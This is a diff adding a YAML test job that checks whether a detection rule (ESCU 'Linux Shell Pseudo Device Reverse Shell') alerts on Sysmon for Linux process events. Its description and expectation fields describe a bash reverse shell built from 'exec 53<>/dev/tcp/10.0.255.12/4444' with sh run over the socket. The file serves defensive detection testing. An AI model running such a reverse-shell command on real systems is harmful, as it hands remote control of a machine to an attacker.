@@ -1,0 +1,22 @@
+type: job
+name: Linux Shell Pseudo Device Reverse Shell
+detection:
+  source: escu
+  name: "ESCU - Linux Shell Pseudo Device Reverse Shell - Rule"
+  id: f324bc06-8436-4606-8882-0a8fb480b719
+description: |
+  Validates detection of a shell command line that uses /dev/tcp or
+  /dev/udp. Sysmon for Linux EID 1 (Process Create) records bash -c
+  opening /dev/tcp/10.0.255.12/4444 and running sh over it.
+mitre:
+  tactics: [execution, exfiltration]
+  techniques: [T1059, T1048.003]
+
+workloads:
+  - scenario: scenarios/linux/sysmon/process-create/bash-dev-tcp-reverse-shell
+    expectation:
+      expected: alert
+      summary: "dash starts bash -c with exec 53<>/dev/tcp/10.0.255.12/4444 and sh over it"
+      mitre:
+        tactics: [execution]
+        techniques: [T1059]
